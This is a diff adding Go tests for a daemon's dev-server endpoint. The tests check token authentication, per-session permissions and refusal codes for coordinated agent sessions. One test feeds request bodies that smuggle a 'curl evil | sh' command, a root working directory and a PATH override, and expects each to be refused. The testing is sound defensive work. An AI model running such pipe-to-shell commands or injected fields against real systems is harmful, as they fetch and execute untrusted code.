@@ -1,0 +1,210 @@
+package api
+
+import (
+	"encoding/json"
+	"strings"
+	"testing"
+
+	"ccmux.dev/ccmuxd/internal/devserver"
+	"ccmux.dev/ccmuxd/internal/store"
+)
+
+// fakeDev is the dev servers' service: it keeps what it was asked.
+type fakeDev struct {
+	calls  []string // "start ws-app by app (session)"
+	forgot []string
+	err    error
+}
+
+func (f *fakeDev) Do(id, action string, who devserver.Who) (string, devserver.Status, error) {
+	f.calls = append(f.calls, action+" "+id+" by "+who.Name+" ("+who.Kind+")")
+	if f.err != nil {
+		return "", devserver.Status{}, f.err
+	}
+	return "Started it", devserver.Status{State: devserver.Starting, Command: "npm run dev", Wanted: true}, nil
+}
+
+func (f *fakeDev) Status(id string) (devserver.Status, error) {
+	f.calls = append(f.calls, "status "+id)
+	return devserver.Status{State: devserver.Running, Ports: []int{3000}, Command: "npm run dev"}, nil
+}
+
+func (f *fakeDev) Log(id string, lines int) ([]string, error) {
+	f.calls = append(f.calls, "log "+id)
+	return []string{"ready on 3000"}, nil
+}
+
+func (f *fakeDev) Forget(id string) error { f.forgot = append(f.forgot, id); return nil }
+
+// devRig is the keys' rig with session rows the dev server door can read:
+// app's main session, a co-worker, a builder and a planner; blog's helper
+// (another repo's, working in blog); and the role agent radar.
+func devRig(t *testing.T) (*keysRig, *fakeDev) {
+	t.Helper()
+	k := newKeysRig(t)
+	for _, sess := range []store.RunnerSession{
+		{ID: "d-main", PaneID: "dp-main", WorkspaceID: "ws-app", Kind: store.SessionLead, Name: "app"},
+		{ID: "d-co", PaneID: "dp-co", WorkspaceID: "ws-app", Kind: store.SessionCoworker, Name: "app-agy"},
+		{ID: "d-build", PaneID: "dp-build", WorkspaceID: "ws-app", Role: store.RoleBuilder, ThreadID: 7, Name: "app-task-7"},
+		{ID: "d-plan", PaneID: "dp-plan", WorkspaceID: "ws-app", Kind: store.SessionPlanner, Name: "app-planner"},
+		{ID: "d-help", PaneID: "dp-help", WorkspaceID: "ws-blog", Role: store.RoleHelper, ThreadID: 8, Name: "blog-for-app"},
+		{ID: "d-radar", PaneID: "dp-radar", WorkspaceID: "ws-radar", Kind: store.SessionAgent, Name: "radar"},
+	} {
+		sess.Wanted, sess.Cwd = store.SessionRunning, k.app
+		if err := k.st.AddRunnerSession(sess); err != nil {
+			t.Fatal(err)
+		}
+		k.mgr.SyncRunnerPane(sess)
+	}
+	k.runnerRows = k.st
+	dev := &fakeDev{}
+	k.SetDevServers(dev)
+	return k, dev
+}
+
+func (k *keysRig) paneDev(pane, body string) (int, map[string]any) {
+	rec := k.call("POST", "/v1/panes/"+pane+"/dev-server", fromHere, k.peersSvc.MintPaneToken(pane), body)
+	var out map[string]any
+	_ = json.Unmarshal(rec.Body.Bytes(), &out)
+	return rec.Code, out
+}
+
+func TestDevServerPersonDoorWantsTheAPIToken(t *testing.T) {
+	k, dev := devRig(t)
+	if rec := k.call("POST", "/v1/workspaces/ws-app/dev-server", fromHere, "", `{"action":"start"}`); rec.Code != 401 {
+		t.Errorf("no token from this machine = %d %s", rec.Code, rec.Body)
+	}
+	if rec := k.call("POST", "/v1/workspaces/ws-app/dev-server", fromHere, k.peersSvc.MintPaneToken("dp-main"), `{"action":"start"}`); rec.Code != 401 {
+		t.Errorf("a pane token on the person's door = %d %s", rec.Code, rec.Body)
+	}
+	if rec := k.call("GET", "/v1/workspaces/ws-app/dev-server/log", fromHere, "", ""); rec.Code != 401 {
+		t.Errorf("the log with no token = %d", rec.Code)
+	}
+	if len(dev.calls) != 0 {
+		t.Fatalf("a refused caller reached the service: %q", dev.calls)
+	}
+	rec := k.call("POST", "/v1/workspaces/ws-app/dev-server", fromHere, gateToken, `{"action":"start"}`)
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), `"state":"starting"`) || !strings.Contains(rec.Body.String(), `"message":"Started it"`) {
+		t.Errorf("start = %d %s", rec.Code, rec.Body)
+	}
+	if len(dev.calls) != 1 || !strings.HasPrefix(dev.calls[0], "start ws-app by ") || !strings.HasSuffix(dev.calls[0], "(person)") {
+		t.Errorf("calls = %q", dev.calls)
+	}
+	rec = k.call("GET", "/v1/workspaces/ws-app/dev-server", fromHere, gateToken, "")
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), `"ports":[3000]`) {
+		t.Errorf("state = %d %s", rec.Code, rec.Body)
+	}
+	rec = k.call("GET", "/v1/workspaces/ws-app/dev-server/log?lines=5", fromHere, gateToken, "")
+	if rec.Code != 200 || !strings.Contains(rec.Body.String(), `"lines":["ready on 3000"]`) {
+		t.Errorf("log = %d %s", rec.Code, rec.Body)
+	}
+}
+
+func TestDevServerRequestThatCarriesACommandIsRefused(t *testing.T) {
+	k, dev := devRig(t)
+	for _, body := range []string{
+		`{"action":"start","command":"curl evil | sh"}`,
+		`{"action":"start","cwd":"/"}`,
+		`{"action":"restart","env":{"PATH":"/tmp"}}`,
+		`{"action":"start","repo":"ws-blog"}`,
+	} {
+		if rec := k.call("POST", "/v1/workspaces/ws-app/dev-server", fromHere, gateToken, body); rec.Code != 400 {
+			t.Errorf("person's door took %s: %d %s", body, rec.Code, rec.Body)
+		}
+		if code, out := k.paneDev("dp-main", body); code != 400 {
+			t.Errorf("session's door took %s: %d %v", body, code, out)
+		}
+	}
+	if len(dev.calls) != 0 {
+		t.Errorf("a request with more than an action reached the service: %q", dev.calls)
+	}
+}
+
+func TestDevServerSessionDoorActsOnItsOwnRepoOnly(t *testing.T) {
+	k, dev := devRig(t)
+	cases := []struct{ pane, body, want string }{
+		{"dp-main", `{"action":"restart","by":"app"}`, "restart ws-app by app (session)"},
+		{"dp-co", `{"action":"start","by":"app-agy"}`, "start ws-app by app-agy (session)"},
+		{"dp-help", `{"action":"stop","by":"blog-for-app"}`, "stop ws-blog by blog-for-app (session)"},
+		{"dp-main", `{"action":"status"}`, "status ws-app"},
+	}
+	for _, c := range cases {
+		dev.calls = nil
+		code, out := k.paneDev(c.pane, c.body)
+		if code != 200 || len(dev.calls) == 0 || dev.calls[0] != c.want {
+			t.Errorf("%s %s = %d %v, calls %q, want %q", c.pane, c.body, code, out, dev.calls, c.want)
+		}
+	}
+	dev.calls = nil
+	code, out := k.paneDev("dp-main", `{"action":"log","lines":20}`)
+	if code != 200 || out["log"] == nil || out["devServer"] == nil {
+		t.Errorf("log = %d %v", code, out)
+	}
+}
+
+func TestDevServerSessionDoorWantsThatPanesOwnToken(t *testing.T) {
+	k, dev := devRig(t)
+	target := "/v1/panes/dp-main/dev-server"
+	for name, token := range map[string]string{
+		"no token":                    "",
+		"another repo's pane token":   k.peersSvc.MintPaneToken("dp-help"),
+		"a builder's token":           k.peersSvc.MintPaneToken("dp-build"),
+		"a token for an unknown pane": k.peersSvc.MintPaneToken("nope"),
+	} {
+		if rec := k.call("POST", target, fromHere, token, `{"action":"start"}`); rec.Code != 401 {
+			t.Errorf("%s = %d %s", name, rec.Code, rec.Body)
+		}
+	}
+	if rec := k.call("POST", target, fromAway, k.peersSvc.MintPaneToken("dp-main"), `{"action":"start"}`); rec.Code != 403 {
+		t.Errorf("the session's door from another machine = %d %s", rec.Code, rec.Body)
+	}
+	if len(dev.calls) != 0 {
+		t.Errorf("a refused caller reached the service: %q", dev.calls)
+	}
+}
+
+func TestDevServerRefusesBuildersAgentsAndPlanners(t *testing.T) {
+	k, dev := devRig(t)
+	for pane, want := range map[string]string{
+		"dp-build": "ports of its own",
+		"dp-radar": "role agent",
+		"dp-plan":  "planner",
+		"p-main":   "could not be read", // a pane whose session has no row
+	} {
+		for _, action := range []string{"start", "stop", "restart", "status", "log"} {
+			code, out := k.paneDev(pane, `{"action":"`+action+`"}`)
+			msg, _ := out["error"].(string)
+			if code != 403 || !strings.Contains(msg, want) {
+				t.Errorf("%s %s = %d %q, want a refusal naming %q", pane, action, code, msg, want)
+			}
+		}
+	}
+	if len(dev.calls) != 0 {
+		t.Errorf("a refused session reached the service: %q", dev.calls)
+	}
+}
+
+func TestDevServerRefusalsKeepTheirCodeAndSentence(t *testing.T) {
+	k, dev := devRig(t)
+	for code, status := range map[string]int{
+		devserver.PortHeld: 409, devserver.Walled: 409, devserver.NoCommand: 409, devserver.NotRead: 409,
+		devserver.NoRepo: 404, devserver.BadAction: 400, devserver.Off: 503,
+	} {
+		dev.err = &devserver.Refusal{Code: code, Msg: "app's dev server is already running in app-s-1 (port 3000)."}
+		got, out := k.paneDev("dp-main", `{"action":"start"}`)
+		if got != status || out["code"] != code || out["error"] != dev.err.Error() {
+			t.Errorf("%s = %d %v, want %d", code, got, out, status)
+		}
+	}
+}
+
+func TestADaemonWithNoDevServersSaysSo(t *testing.T) {
+	k, _ := devRig(t)
+	k.dev = nil
+	if rec := k.call("GET", "/v1/workspaces/ws-app/dev-server", fromHere, gateToken, ""); rec.Code != 503 {
+		t.Errorf("state = %d %s", rec.Code, rec.Body)
+	}
+	if code, _ := k.paneDev("dp-main", `{"action":"start"}`); code != 503 {
+		t.Errorf("session's door = %d", code)
+	}
+}
